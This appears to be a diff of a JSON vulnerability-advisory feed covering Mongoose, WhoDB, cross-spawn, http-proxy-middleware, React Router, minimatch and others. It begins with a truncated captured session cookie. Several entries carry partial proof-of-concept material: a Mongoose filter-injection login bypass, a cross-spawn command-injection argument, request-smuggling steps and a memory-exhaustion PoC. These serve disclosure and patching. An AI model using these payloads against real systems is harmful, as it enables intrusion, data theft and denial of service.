XSRF-TOKEN=eyJpdiI6Ilp1alI5YUpNZnMzL2V0NEZiUm9wemc9PSIsInZhbHVlIjoiN1lhL2RhVG05MGtab2paOS90ZHJuQVdmUHNmbFRlbUpaekVKZUlxWnQyOWRYbm5IWENzMmJFZ0QvNjlNRnNjMnFHM3B1bGZJWVcyeXMxWG1sWW4rWnNiRFFVcXk2U3BFbHBDYWF4SnlFSE5rLzZ1QWFxem9mTHo3NER0eDVKUXEiLCJtYWMiOiI3ZThlOTEzZjY1MjdmNDc5NDY5MWU3MmRjOWU5ZTdjYTNjODQyOTllZjg3YWNiZTdhNTAzNjhmZmM0NTUyYTI0IiwidGFnIjoiIn0%3D; tastyigniter_session=eyJpdiI6Ik4rSWJ",
+      "publishedAt": "2026-11-25T21:52:15Z",
+      "updatedAt": "2026-12-04T17:16:21Z",
+      "url": "https://github.com/advisories/GHSA-mqg7-fw3f-mhp7",
+      "references": [
+        "https://github.com/tastyigniter/TastyIgniter/security/advisories/GHSA-mqg7-fw3f-mhp7",
+        "https://github.com/tastyigniter/core/commit/c6f99d7f47d20c144721c7a1044213f52c9b570f",
+        "https://github.com/tastyigniter/core/releases/tag/v4.3.1",
+        "https://github.com/advisories/GHSA-mqg7-fw3f-mhp7",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-69177",
+        "https://github.com/tastyigniter/TastyIgniter/releases/tag/v4.3.1"
+      ],
+      "patchUrls": [
+        "https://github.com/tastyigniter/core/commit/c6f99d7f47d20c144721c7a1044213f52c9b570f"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "tastyigniter/tastyigniter",
+          "lt": "4.3.1",
+          "id": "CVE-2026-69177",
+          "ghsaId": "GHSA-mqg7-fw3f-mhp7",
+          "cve": "CVE-2026-69177",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "TastyIgniter allows stored XSS via file upload"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0085
     },
     {
       "id": "CVE-2026-141526",
@@ -10361,6 +10538,126 @@
       "epss": 0.0084
     },
     {
+      "id": "CVE-2026-142595",
+      "ghsaId": "GHSA-25v4-hrwm-qj9f",
+      "cve": "CVE-2026-142595",
+      "cwe": "CWE-943",
+      "sev": "medium",
+      "summary": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`",
+      "description": "### Summary\n\nMongoose's `sanitizeFilter` option is meant to block query selector injection. Before this fix, it only refused four top-level operators by name: `$jsonSchema`, `$where`, `$expr` and `$text`. Any other top-level `$` operator was passed to MongoDB unchanged. That includes undocumented internal operators like `$_internalSchemaXor` and `$_internalSchemaCond`, which take sub-filters, and `sanitizeFilter` never inspected those sub-filters. An attacker who controls the keys of a query filter could use them to slip arbitrary query selectors like `$ne` or `$regex` past `sanitizeFilter`.\n\n### Details\n\nWith `sanitizeFilter` enabled, Mongoose:\n\n- wraps any object value containing `$` keys in `$eq`, so `{ password: { $ne: null } }` becomes `{ password: { $eq: { $ne: null } } }`;\n- recurses into `$and`, `$or` and `$nor`;\n- throws on `$jsonSchema`, `$where`, `$expr` and `$text` unless the value is wrapped in `mongoose.trusted()`.\n\nEvery other top-level key starting with `$` was left alone. MongoDB accepts several internal match expressions at the top level that contain nested filters, for example:\n\n- `$_internalSchemaXor: [filter1, filter2]`\n- `$_internalSchemaCond: [ifFilter, thenFilter, elseFilter]`\n\nBecause `sanitizeFilter` doesn't recurse into these, the nested filters can contain any query selector.\n\nThe fix makes `sanitizeFilter` refuse every top-level key that starts with `$`, except `$and`, `$or` and `$nor`, which it recurses into, and values wrapped in `mongoose.trusted()`. Nested `$and`/`$or`/`$nor` filters are checked the same way. This also means `sanitizeFilter` now refuses:\n\n- **`$comment`:** a user-supplied comment ends up in MongoDB's profiler and logs. Use `Query.prototype.comment()` instead, which sets the comment outside the filter.\n- **`$sampleRate`, `$alwaysTrue`, `$alwaysFalse`, and top-level `$ref`/`$id`/`$db`.**\n\nA top-level `$`-prefixed field name can't be queried with a plain equality filter in the first place: MongoDB rejects `{ $userId: 42 }` with \"unknown top level operator\". So the fix doesn't prevent any query that previously worked.\n\n### Proof of concept\n\n```javascript\nconst User = mongoose.model('User', new mongoose.Schema({ username: String, password: String }));\nawait User.create({ username: 'admin', password: 'hunter2' });\n\n// Attacker controls the filter, e.g. `User.findOne(req.body)`\nconst login = filter => User.findOne(filter).setOptions({ sanitizeFilter: true });\n\n// Blocked as expected: `$ne` is wrapped in `$eq`, so ",
+      "publishedAt": "2026-12-04T00:05:04Z",
+      "updatedAt": "2026-12-04T00:05:05Z",
+      "url": "https://github.com/advisories/GHSA-25v4-hrwm-qj9f",
+      "references": [
+        "https://github.com/Automattic/mongoose/security/advisories/GHSA-25v4-hrwm-qj9f",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-142595",
+        "https://github.com/Automattic/mongoose/commit/34e76947cc8a9ceb916c233aec01aea060bc3dba",
+        "https://github.com/Automattic/mongoose/commit/3e5f4c8b30ef42db1ab9f2794dc77c95f21d3835",
+        "https://github.com/Automattic/mongoose/commit/4627d2fc572a943ee7afe26a1bcebe493dbd2508",
+        "https://github.com/Automattic/mongoose/commit/c6a4c95f9b15d81a352f2934c91b64ece583c2db",
+        "https://github.com/Automattic/mongoose/releases/tag/7.8.14",
+        "https://github.com/Automattic/mongoose/releases/tag/8.24.10",
+        "https://github.com/Automattic/mongoose/releases/tag/9.12.2",
+        "https://github.com/advisories/GHSA-25v4-hrwm-qj9f"
+      ],
+      "patchUrls": [
+        "https://github.com/Automattic/mongoose/commit/34e76947cc8a9ceb916c233aec01aea060bc3dba",
+        "https://github.com/Automattic/mongoose/commit/3e5f4c8b30ef42db1ab9f2794dc77c95f21d3835",
+        "https://github.com/Automattic/mongoose/commit/4627d2fc572a943ee7afe26a1bcebe493dbd2508",
+        "https://github.com/Automattic/mongoose/commit/c6a4c95f9b15d81a352f2934c91b64ece583c2db"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "mongoose",
+          "lt": "6.13.13",
+          "id": "CVE-2026-142595",
+          "ghsaId": "GHSA-25v4-hrwm-qj9f",
+          "cve": "CVE-2026-142595",
+          "cwe": "CWE-943",
+          "sev": "medium",
+          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "mongoose",
+          "ge": "7.0.0",
+          "lt": "7.8.14",
+          "id": "CVE-2026-142595",
+          "ghsaId": "GHSA-25v4-hrwm-qj9f",
+          "cve": "CVE-2026-142595",
+          "cwe": "CWE-943",
+          "sev": "medium",
+          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "mongoose",
+          "ge": "8.0.0",
+          "lt": "8.24.10",
+          "id": "CVE-2026-142595",
+          "ghsaId": "GHSA-25v4-hrwm-qj9f",
+          "cve": "CVE-2026-142595",
+          "cwe": "CWE-943",
+          "sev": "medium",
+          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "mongoose",
+          "ge": "9.0.0",
+          "lt": "9.12.2",
+          "id": "CVE-2026-142595",
+          "ghsaId": "GHSA-25v4-hrwm-qj9f",
+          "cve": "CVE-2026-142595",
+          "cwe": "CWE-943",
+          "sev": "medium",
+          "note": "Mongoose: `sanitizeFilter` bypass via MongoDB internal top-level query operators such as `$_internalSchemaXor`"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0083
+    },
+    {
+      "id": "CVE-2026-142651",
+      "ghsaId": "GHSA-2mwr-p8j5-rm33",
+      "cve": "CVE-2026-142651",
+      "cwe": "CWE-73",
+      "sev": "high",
+      "summary": "WhoDB: Unauthenticated host file read through forged profile trust",
+      "description": "## Summary\n\nWhoDB accepted a client-controlled `IsProfile` flag from legacy Bearer and `Token` cookie credentials. Setting this flag to `true` allowed an unauthenticated requester to pass arbitrary advanced MySQL connection options, including `allowAllFiles=true`, to `go-sql-driver/mysql`.\n\nAn attacker who can reach WhoDB and operate a MySQL server reachable from the WhoDB host can make the driver answer a `LOAD DATA LOCAL INFILE` request with a file from the WhoDB host. Files are limited to those readable by the WhoDB process, and their contents are sent to the attacker-controlled MySQL server.\n\nThis is a bypass of the trust boundary introduced while remediating CVE-2025-24787 / GHSA-c7w4-9wv8-7x7c. It has a distinct root cause and affected-version range, so it is tracked separately.\n\n## Affected path\n\nThe legacy credential middleware decoded attacker-supplied JSON directly into `Credentials`, including `IsProfile`. Inline credentials skipped server-side profile resolution, so the attacker-supplied trust flag survived.\n\nWhen `IsProfile` was true, the shared GORM connection parser copied otherwise-unrecognized advanced options into the MySQL DSN. This allowed `allowAllFiles=true` to enable unrestricted handling of MySQL `LOCAL INFILE` requests.\n\nThe attack does not require a WhoDB account, an existing session, a CSRF token, or user interaction.\n\n## Maintainer validation\n\nThe maintainers reproduced the complete data path against the vulnerable code:\n\n1. An unauthenticated Bearer credential containing `IsProfile: true` and `allowAllFiles: true` was accepted.\n2. `allowAllFiles` reached the MySQL driver configuration.\n3. A controlled MySQL server requested a chosen local file and received its contents byte-for-byte.\n\nThe issue is confirmed in releases through `0.131.0`. The vulnerable profile-option path first appears in `0.47.0`.\n\n## Impact\n\nThis permits unauthenticated disclosure of files readable by the WhoDB process. Depending on deployment configuration, those files may include application configuration, environment-backed secrets, database credentials, API keys, or other host data.\n\n## Remediation\n\nCommit `06d0670caeffee82bef5b1c9721ae1ccc39cbbcd` fixes the reported route by:\n\n- clearing client-supplied `IsProfile` before any credential processing;\n- restoring profile trust only through server-side saved-profile resolution; and\n- restricting client overrides of stored profiles to supported database selection, preventing connection targets, secrets, TLS p",
+      "publishedAt": "2026-12-03T17:52:26Z",
+      "updatedAt": "2026-12-03T17:52:28Z",
+      "url": "https://github.com/advisories/GHSA-2mwr-p8j5-rm33",
+      "references": [
+        "https://github.com/clidey/whodb/security/advisories/GHSA-2mwr-p8j5-rm33",
+        "https://github.com/clidey/whodb/commit/06d0670caeffee82bef5b1c9721ae1ccc39cbbcd",
+        "https://github.com/clidey/whodb/commit/cf6828f1a57fda2ef7889a9e755cc2dffc4b3516",
+        "https://github.com/clidey/whodb/releases/tag/0.134.0",
+        "https://github.com/advisories/GHSA-2mwr-p8j5-rm33"
+      ],
+      "patchUrls": [
+        "https://github.com/clidey/whodb/commit/06d0670caeffee82bef5b1c9721ae1ccc39cbbcd",
+        "https://github.com/clidey/whodb/commit/cf6828f1a57fda2ef7889a9e755cc2dffc4b3516"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/clidey/whodb/core",
+          "ge": "0.0.0-20250216100606-65ab5cd3ca8f",
+          "lt": "0.0.0-20260929145727-cf6828f1a57f",
+          "id": "CVE-2026-142651",
+          "ghsaId": "GHSA-2mwr-p8j5-rm33",
+          "cve": "CVE-2026-142651",
+          "cwe": "CWE-73",
+          "sev": "high",
+          "note": "WhoDB: Unauthenticated host file read through forged profile trust"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0083
+    },
+    {
       "id": "CVE-2026-140235",
       "ghsaId": "GHSA-rgjp-p5j7-w36x",
       "cve": "CVE-2026-140235",
@@ -10435,6 +10732,62 @@
       ],
       "kev": false,
       "epss": 0.0083
+    },
+    {
+      "id": "CVE-2026-137197",
+      "ghsaId": "GHSA-w3gc-668g-rf8f",
+      "cve": "CVE-2026-137197",
+      "cwe": "CWE-78",
+      "sev": "high",
+      "summary": "cross-spawn: Command injection on Windows when the command is not a plain program name or path",
+      "description": "### Impact\n\nOn Windows, cross-spawn runs commands that aren't executables, such as batch files (`.bat` and `.cmd`), through `cmd.exe`, and escapes their arguments for it. Batch files need a stricter escaping, because `cmd.exe` parses their arguments a second time. 7.1.0 and 6.0.7 fixed that escaping ([GHSA-ghv9-86vm-4v8m](https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-ghv9-86vm-4v8m)), but it only applies when cross-spawn detects that the command is a batch file.\n\nThe detection could be bypassed when the command isn't written as a plain program name or path, while `cmd.exe` still runs a batch file:\n\n- the command contains double quotes, e.g. `spawn('\"tool.bat\"', args)` or `spawn('\"tool\"', args)`;\n- the command contains a space, tab, `,`, `;` or `=`, where `cmd.exe` ends the command name, e.g. `spawn('npm install', args)`, which runs `npm.cmd`;\n- the command ends with a tab or other whitespace;\n- the `PATHEXT` passed in `options.env` makes `cmd.exe` find a batch file that the parent's `PATHEXT` doesn't.\n\nIn those cases the arguments were escaped for a regular program, and an argument such as `\"&calc` could run arbitrary commands.\n\nApplications are affected if they run on Windows, pass a command in one of these forms, and pass untrusted input as arguments.\n\n### Patches\n\nFixed in 7.1.1 and 6.0.8. The command is now always quoted when it runs through `cmd.exe`, so `cmd.exe` treats it as a single name. Double quotes are removed from it first, since Windows file names can't contain them, and it's looked up with the child's `PATHEXT`. As a consequence, the command must be the name or path of a single program, as documented: `spawn('npm install')` now fails with `ENOENT`, like on other platforms.\n\nVersions before 6.0.0 are not maintained and won't be fixed. Upgrade to 7.1.1, or force it with `overrides` in `package.json`.\n\n### Workarounds\n\nPass the program as the command and its arguments in `args`, without quotes, e.g. `spawn('npm', ['install', ...])`, and don't set `PATHEXT` in `options.env`.",
+      "publishedAt": "2026-12-04T19:52:52Z",
+      "updatedAt": "2026-12-04T19:52:52Z",
+      "url": "https://github.com/advisories/GHSA-w3gc-668g-rf8f",
+      "references": [
+        "https://github.com/moxystudio/node-cross-spawn/security/advisories/GHSA-w3gc-668g-rf8f",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-137197",
+        "https://github.com/moxystudio/node-cross-spawn/pull/196",
+        "https://github.com/moxystudio/node-cross-spawn/pull/197",
+        "https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16",
+        "https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9",
+        "https://github.com/moxystudio/node-cross-spawn/releases/tag/v6.0.8",
+        "https://github.com/moxystudio/node-cross-spawn/releases/tag/v7.1.1",
+        "https://github.com/advisories/GHSA-w3gc-668g-rf8f"
+      ],
+      "patchUrls": [
+        "https://github.com/moxystudio/node-cross-spawn/pull/196",
+        "https://github.com/moxystudio/node-cross-spawn/pull/197",
+        "https://github.com/moxystudio/node-cross-spawn/commit/4a15965b05415e9f817315206771b25558804b16",
+        "https://github.com/moxystudio/node-cross-spawn/commit/d0ead352a7380492cbb0f6548fa86f19448323c9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "cross-spawn",
+          "ge": "7.0.0",
+          "lt": "7.1.1",
+          "id": "CVE-2026-137197",
+          "ghsaId": "GHSA-w3gc-668g-rf8f",
+          "cve": "CVE-2026-137197",
+          "cwe": "CWE-78",
+          "sev": "high",
+          "note": "cross-spawn: Command injection on Windows when the command is not a plain program name or path"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "cross-spawn",
+          "lt": "6.0.8",
+          "id": "CVE-2026-137197",
+          "ghsaId": "GHSA-w3gc-668g-rf8f",
+          "cve": "CVE-2026-137197",
+          "cwe": "CWE-78",
+          "sev": "high",
+          "note": "cross-spawn: Command injection on Windows when the command is not a plain program name or path"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0082
     },
     {
       "id": "CVE-2026-142593",
@@ -10806,6 +11159,80 @@
       ],
       "kev": false,
       "epss": 0.008
+    },
+    {
+      "id": "CVE-2026-140103",
+      "ghsaId": "GHSA-vp89-2qrg-8fwc",
+      "cve": "CVE-2026-140103",
+      "cwe": "CWE-444",
+      "sev": "medium",
+      "summary": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival",
+      "description": "### Summary\n\n`fixRequestBody` treats `req.readableLength === 0` as proof that a body parser consumed the request body. The same value is observed before any body byte has arrived. An unauthenticated client can therefore send the request headers first, wait one event-loop turn, and then send a body containing a complete second HTTP request.\n\nWhen a body-parser 1.x parser declined the declared media type, it has already assigned a truthy `req.body` but has not consumed the stream. `fixRequestBody` serializes that empty body, changes the upstream `Content-Length`, and writes it. `httpxy` subsequently pipes the still-live request stream into the same upstream request. The backend consumes the synthesized body at the declared length and parses the attacker's withheld bytes as a second request on the persistent connection.\n\nThat second request bypasses the gateway's route filter, explicit `/admin` denial, and trusted-header normalization. On the default 4.2.0 upstream pool, a following request can also receive the smuggled request's response. The PoC below uses no attacker credential: a public `/api/thing` request produces a backend `/admin/secret` request carrying the attacker-selected internal identity header, and an attacker-controlled follow-up receives `SECRET_ADMIN_ONLY`.\n\n### Details\n\nThe vulnerable guard is in [`src/handlers/fix-request-body.ts:30-39`](https://github.com/chimurai/http-proxy-middleware/blob/1c8255248e619ec01fd20e6eb1f660f7a1e38221/src/handlers/fix-request-body.ts#L30-L39):\n\n```ts\n// skip fixRequestBody() when req.readableLength not 0 (bodyParser failure)\nif (req.readableLength !== 0) {\n  return;\n}\n\nconst requestBody = req.body;\n\nif (!requestBody) {\n  return;\n}\n```\n\n`readableLength` reports bytes currently buffered in the readable queue. It is zero both after a parser drains the stream and before the client sends the body. The client controls which state applies by controlling body arrival.\n\nWith body-parser 1.20.3, [`json()` assigns `req.body = req.body || {}` before its media-type test](https://github.com/expressjs/body-parser/blob/1.20.3/lib/types/json.js#L101-L123). A request declared as `application/x-www-form-urlencoded` therefore reaches the proxy with a truthy empty object even when only `express.json()` is mounted. [Body-parser 2.2.0 initializes a previously absent body to `undefined`](https://github.com/expressjs/body-parser/blob/2.2.0/lib/types/json.js#L86-L95), so the second guard returns; the relevant prerequisite is the body-",
+      "publishedAt": "2026-12-01T18:15:48Z",
+      "updatedAt": "2026-12-01T18:15:49Z",
+      "url": "https://github.com/advisories/GHSA-vp89-2qrg-8fwc",
+      "references": [
+        "https://github.com/chimurai/http-proxy-middleware/security/advisories/GHSA-vp89-2qrg-8fwc",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-140103",
+        "https://github.com/chimurai/http-proxy-middleware/pull/1309",
+        "https://github.com/chimurai/http-proxy-middleware/pull/1310",
+        "https://github.com/chimurai/http-proxy-middleware/pull/1311",
+        "https://github.com/chimurai/http-proxy-middleware/commit/32b56d3f22f0c77eed6828abef84104dacf202f4",
+        "https://github.com/chimurai/http-proxy-middleware/commit/412856f29168a815aeb2ede15266d7097b9060cc",
+        "https://github.com/chimurai/http-proxy-middleware/commit/77febf656f730ca28cd2188ba372aa4fa98f9404",
+        "https://github.com/chimurai/http-proxy-middleware/releases/tag/v2.0.11",
+        "https://github.com/chimurai/http-proxy-middleware/releases/tag/v3.0.8",
+        "https://github.com/chimurai/http-proxy-middleware/releases/tag/v4.2.1",
+        "https://github.com/advisories/GHSA-vp89-2qrg-8fwc"
+      ],
+      "patchUrls": [
+        "https://github.com/chimurai/http-proxy-middleware/pull/1309",
+        "https://github.com/chimurai/http-proxy-middleware/pull/1310",
+        "https://github.com/chimurai/http-proxy-middleware/pull/1311",
+        "https://github.com/chimurai/http-proxy-middleware/commit/32b56d3f22f0c77eed6828abef84104dacf202f4",
+        "https://github.com/chimurai/http-proxy-middleware/commit/412856f29168a815aeb2ede15266d7097b9060cc",
+        "https://github.com/chimurai/http-proxy-middleware/commit/77febf656f730ca28cd2188ba372aa4fa98f9404"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "http-proxy-middleware",
+          "ge": "4.0.0-beta.0",
+          "lt": "4.2.1",
+          "id": "CVE-2026-140103",
+          "ghsaId": "GHSA-vp89-2qrg-8fwc",
+          "cve": "CVE-2026-140103",
+          "cwe": "CWE-444",
+          "sev": "medium",
+          "note": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "http-proxy-middleware",
+          "ge": "3.0.5",
+          "lt": "3.0.10",
+          "id": "CVE-2026-140103",
+          "ghsaId": "GHSA-vp89-2qrg-8fwc",
+          "cve": "CVE-2026-140103",
+          "cwe": "CWE-444",
+          "sev": "medium",
+          "note": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "http-proxy-middleware",
+          "ge": "2.0.9",
+          "lt": "2.0.11",
+          "id": "CVE-2026-140103",
+          "ghsaId": "GHSA-vp89-2qrg-8fwc",
+          "cve": "CVE-2026-140103",
+          "cwe": "CWE-444",
+          "sev": "medium",
+          "note": "http-proxy-middleware smuggles a second request when fixRequestBody runs before body arrival"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0079
     },
     {
       "id": "CVE-2026-12151",
@@ -11391,6 +11818,106 @@
       ],
       "kev": false,
       "epss": 0.0076
+    },
+    {
+      "id": "CVE-2023-49092",
+      "ghsaId": "GHSA-c38w-74pg-36hr",
+      "cve": "CVE-2023-49092",
+      "cwe": "CWE-203",
+      "sev": "medium",
+      "summary": "Marvin Attack: potential key recovery through timing sidechannels",
+      "description": "### Impact\nDue to a non-constant-time implementation, information about the private key is leaked through timing information which is observable over the network. An attacker may be able to use that information to recover the key.\n\n### Patches\nNo patch is yet available, however work is underway to migrate to a fully constant-time implementation.\n\n### Workarounds\nThe only currently available workaround is to avoid using the `rsa` crate in settings where attackers are able to observe timing information, e.g. local use on a non-compromised computer is fine.\n\n### References\nThis vulnerability was discovered as part of the \"Marvin Attack\", which revealed several implementations of RSA including OpenSSL had not properly mitigated timing sidechannel attacks.\n\n- https://rustsec.org/advisories/RUSTSEC-2023-0071.html\n- https://people.redhat.com/~hkario/marvin/\n- https://github.com/RustCrypto/RSA/issues/19",
+      "publishedAt": "2023-11-28T23:28:27Z",
+      "updatedAt": "2026-12-04T16:58:59Z",
+      "url": "https://github.com/advisories/GHSA-c38w-74pg-36hr",
+      "references": [
+        "https://github.com/RustCrypto/RSA/security/advisories/GHSA-c38w-74pg-36hr",
+        "https://nvd.nist.gov/vuln/detail/CVE-2023-49092",
+        "https://github.com/RustCrypto/RSA/issues/19#issuecomment-1822995643",
+        "https://rustsec.org/advisories/RUSTSEC-2023-0071.html",
+        "https://github.com/RustCrypto/RSA/issues/626",
+        "https://github.com/RustCrypto/RSA/pull/680",
+        "https://github.com/RustCrypto/RSA/pull/702",
+        "https://github.com/advisories/GHSA-c38w-74pg-36hr"
+      ],
+      "patchUrls": [
+        "https://github.com/RustCrypto/RSA/pull/680",
+        "https://github.com/RustCrypto/RSA/pull/702"
+      ],
+      "packages": [
+        {
+          "ecosystem": "cargo",
+          "name": "rsa",
+          "lt": "0.10.0",
+          "id": "CVE-2023-49092",
+          "ghsaId": "GHSA-c38w-74pg-36hr",
+          "cve": "CVE-2023-49092",
+          "cwe": "CWE-203",
+          "sev": "medium",
+          "note": "Marvin Attack: potential key recovery through timing sidechannels"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0075
+    },
+    {
+      "id": "CVE-2026-139998",
+      "ghsaId": "GHSA-x8j4-g9rr-8j87",
+      "cve": "CVE-2026-139998",
+      "cwe": "CWE-400",
+      "sev": "high",
+      "summary": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling",
+      "description": "A vulnerability in React Router’s route matching may cause excessive CPU consumption when processing specially crafted paths, potentially resulting in denial of service.\n\n**Affected Modes:** Declarative, Data, Framework, RSC Data (unstable), and RSC Framework (unstable).\n\nImpact may occur in the browser or on the server, depending on where route matching runs.",
+      "publishedAt": "2026-12-01T18:28:24Z",
+      "updatedAt": "2026-12-01T18:28:26Z",
+      "url": "https://github.com/advisories/GHSA-x8j4-g9rr-8j87",
+      "references": [
+        "https://github.com/remix-run/react-router/security/advisories/GHSA-x8j4-g9rr-8j87",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-139998",
+        "https://github.com/remix-run/react-router/pull/15417",
+        "https://github.com/remix-run/react-router/pull/15423",
+        "https://github.com/remix-run/react-router/commit/308d206e9afe75f8ac20f1028fe93491302bbf8c",
+        "https://github.com/remix-run/react-router/commit/6cc6f7a657e5808a510627ac6d9c0456ddeda9f0",
+        "https://github.com/remix-run/react-router/blob/main/CHANGELOG.md#v831",
+        "https://github.com/remix-run/react-router/blob/v7/CHANGELOG.md#v7183",
+        "https://github.com/remix-run/react-router/releases/tag/react-router@7.18.3",
+        "https://github.com/remix-run/react-router/releases/tag/react-router@8.3.1",
+        "https://github.com/advisories/GHSA-x8j4-g9rr-8j87"
+      ],
+      "patchUrls": [
+        "https://github.com/remix-run/react-router/pull/15417",
+        "https://github.com/remix-run/react-router/pull/15423",
+        "https://github.com/remix-run/react-router/commit/308d206e9afe75f8ac20f1028fe93491302bbf8c",
+        "https://github.com/remix-run/react-router/commit/6cc6f7a657e5808a510627ac6d9c0456ddeda9f0"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "react-router",
+          "ge": "6.0.0",
+          "lt": "7.18.3",
+          "id": "CVE-2026-139998",
+          "ghsaId": "GHSA-x8j4-g9rr-8j87",
+          "cve": "CVE-2026-139998",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "react-router",
+          "ge": "8.0.0",
+          "lt": "8.3.1",
+          "id": "CVE-2026-139998",
+          "ghsaId": "GHSA-x8j4-g9rr-8j87",
+          "cve": "CVE-2026-139998",
+          "cwe": "CWE-400",
+          "sev": "high",
+          "note": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0075
     },
     {
       "id": "CVE-2026-59192",
@@ -12024,65 +12551,6 @@
       "epss": 0.0074
     },
     {
-      "id": "CVE-2026-139998",
-      "ghsaId": "GHSA-x8j4-g9rr-8j87",
-      "cve": "CVE-2026-139998",
-      "cwe": "CWE-400",
-      "sev": "high",
-      "summary": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling",
-      "description": "A vulnerability in React Router’s route matching may cause excessive CPU consumption when processing specially crafted paths, potentially resulting in denial of service.\n\n**Affected Modes:** Declarative, Data, Framework, RSC Data (unstable), and RSC Framework (unstable).\n\nImpact may occur in the browser or on the server, depending on where route matching runs.",
-      "publishedAt": "2026-12-01T18:28:24Z",
-      "updatedAt": "2026-12-01T18:28:26Z",
-      "url": "https://github.com/advisories/GHSA-x8j4-g9rr-8j87",
-      "references": [
-        "https://github.com/remix-run/react-router/security/advisories/GHSA-x8j4-g9rr-8j87",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-139998",
-        "https://github.com/remix-run/react-router/pull/15417",
-        "https://github.com/remix-run/react-router/pull/15423",
-        "https://github.com/remix-run/react-router/commit/308d206e9afe75f8ac20f1028fe93491302bbf8c",
-        "https://github.com/remix-run/react-router/commit/6cc6f7a657e5808a510627ac6d9c0456ddeda9f0",
-        "https://github.com/remix-run/react-router/blob/main/CHANGELOG.md#v831",
-        "https://github.com/remix-run/react-router/blob/v7/CHANGELOG.md#v7183",
-        "https://github.com/remix-run/react-router/releases/tag/react-router@7.18.3",
-        "https://github.com/remix-run/react-router/releases/tag/react-router@8.3.1",
-        "https://github.com/advisories/GHSA-x8j4-g9rr-8j87"
-      ],
-      "patchUrls": [
-        "https://github.com/remix-run/react-router/pull/15417",
-        "https://github.com/remix-run/react-router/pull/15423",
-        "https://github.com/remix-run/react-router/commit/308d206e9afe75f8ac20f1028fe93491302bbf8c",
-        "https://github.com/remix-run/react-router/commit/6cc6f7a657e5808a510627ac6d9c0456ddeda9f0"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "react-router",
-          "ge": "6.0.0",
-          "lt": "7.18.3",
-          "id": "CVE-2026-139998",
-          "ghsaId": "GHSA-x8j4-g9rr-8j87",
-          "cve": "CVE-2026-139998",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "react-router",
-          "ge": "8.0.0",
-          "lt": "8.3.1",
-          "id": "CVE-2026-139998",
-          "ghsaId": "GHSA-x8j4-g9rr-8j87",
-          "cve": "CVE-2026-139998",
-          "cwe": "CWE-400",
-          "sev": "high",
-          "note": "React Router: Polynomial-time ReDoS in matchPath and matchRoutes trailing-slash handling"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0073
-    },
-    {
       "id": "CVE-2025-30159",
       "ghsaId": "GHSA-fw82-87p8-v6hp",
       "cve": "CVE-2025-30159",
@@ -12371,6 +12839,43 @@
       "epss": 0.0073
     },
     {
+      "id": "CVE-2026-140007",
+      "ghsaId": "GHSA-hqmv-qgp3-jx75",
+      "cve": "CVE-2026-140007",
+      "cwe": "CWE-400",
+      "sev": "medium",
+      "summary": "minimatch: Global pattern cache retains large expansions, enabling memory exhaustion",
+      "description": "## Summary\n\nminimatch 11.0.3 through 11.0.7 retain the 256 most recent compiled `Minimatch` objects in a module-level cache. The cache is bounded only by entry count; each object can retain up to 100,000 expanded pattern rows. An application that passes untrusted, unique patterns to the top-level `minimatch()` function can therefore be terminated with a few very small inputs.\n\n## Root cause\n\nCommit `52d2aecceb71dae7f1b19675e74e044eb472c1e6` changed `minimatch()` to store each compiled object in a 256-entry `Map`. The key includes the complete pattern and options, so unique attacker-controlled patterns create distinct retained entries. There is no total cache-weight or per-entry expansion limit below the existing `braceExpandMax` default of 100,000.\n\nThe cache first ships in 11.0.3. Version 11.0.1 is a confirmed negative control.\n\n## Proof of concept\n\nInstall minimatch 11.0.4, save as `poc.mjs`, and run with `node --max-old-space-size=128 --expose-gc poc.mjs`:\n\n```js\nimport { minimatch } from 'minimatch'\n\nfor (let i = 0; i 